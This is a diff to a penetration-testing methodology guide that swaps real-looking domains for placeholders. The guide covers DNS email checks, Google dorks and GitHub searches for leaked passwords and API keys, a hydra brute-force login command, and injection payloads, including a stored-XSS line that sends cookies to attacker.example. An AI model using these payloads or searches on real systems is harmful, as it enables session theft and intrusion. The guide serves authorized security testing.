@@ -691,16 +691,16 @@ Use the [web assessment guide](../WebAppSecurity/methodology.md) to document per
 ### Phase 4: Email Security Assessment (1-2 hours)
 ```bash
 # SPF record check
-dig target.com TXT | grep spf
+dig example.test TXT | grep spf
 
 # DMARC record check
-dig _dmarc.target.com TXT
+dig _dmarc.example.test TXT
 
 # DKIM record check
-dig default._domainkey.target.com TXT
+dig default._domainkey.example.test TXT
 
 # MX record check
-dig target.com MX
+dig example.test MX
 ```
 
 ### Phase 5: Cloud Asset Discovery (2-4 hours)
@@ -725,15 +725,15 @@ grep -r "secret\|password\|token" source_code/
 ### Phase 6: Information Leakage Check (2-3 hours)
 ```bash
 # Google dorking
-site:target.com filetype:pdf
-site:target.com inurl:admin
-site:target.com intitle:"index of"
-site:target.com ext:sql | ext:txt | ext:log
+site:example.test filetype:pdf
+site:example.test inurl:admin
+site:example.test intitle:"index of"
+site:example.test ext:sql | ext:txt | ext:log
 
 # GitHub reconnaissance
-# Search for: "company.com" password
-# Search for: "company.com" api_key
-# Search for: "company.com" secret
+# Search for: "example.com" password
+# Search for: "example.com" api_key
+# Search for: "example.com" secret
 
 # Pastebin/paste sites
 # Search for company domain
@@ -768,9 +768,9 @@ site:target.com ext:sql | ext:txt | ext:log
 □ Identify technologies used
 
 # Tools
-whatweb -a 3 https://target.com
-wappalyzer
-builtwith.com
+whatweb -a 3 https://example.test
+# Wappalyzer requires a separately installed supported client or browser extension.
+# BuiltWith is a web service: https://builtwith.com/example.test
 ```
 
 ### Phase 2: Authentication Testing
@@ -785,7 +785,7 @@ builtwith.com
 □ Multi-factor authentication bypass
 
 # Brute force (authorized testing only)
-hydra -l admin -P passwords.txt https://target.com http-post-form "/login:username=^USER^&password=^PASS^:F=incorrect"
+hydra -l admin -P passwords.txt example.test https-post-form "/login:username=^USER^&password=^PASS^:F=incorrect"
 
 # Session testing
 # Check cookie flags: Secure, HttpOnly, SameSite
@@ -830,7 +830,7 @@ admin'--
 <svg onload=alert('XSS')>
 
 # Stored XSS
-<script>document.location='http://attacker.com/?c='+document.cookie</script>
+<script>document.location='http://attacker.example/?c='+document.cookie</script>
 
 # DOM XSS
 # Check JavaScript that processes URL parameters
@@ -897,12 +897,12 @@ The fields in this fenced example are **intentional fill-in values**, not comple
 [Detailed description of vulnerability]
 
 ## Affected Components
-- URL: https://target.com/vulnerable-page
+- URL: https://example.test/vulnerable-page
 - Parameter: vulnerable_param
 - HTTP Method: POST
 
 ## Proof of Concept
-1. Navigate to: https://target.com/vulnerable-page
+1. Navigate to: https://example.test/vulnerable-page
 2. Enter payload: [payload]
 3. Observe: [result]
 
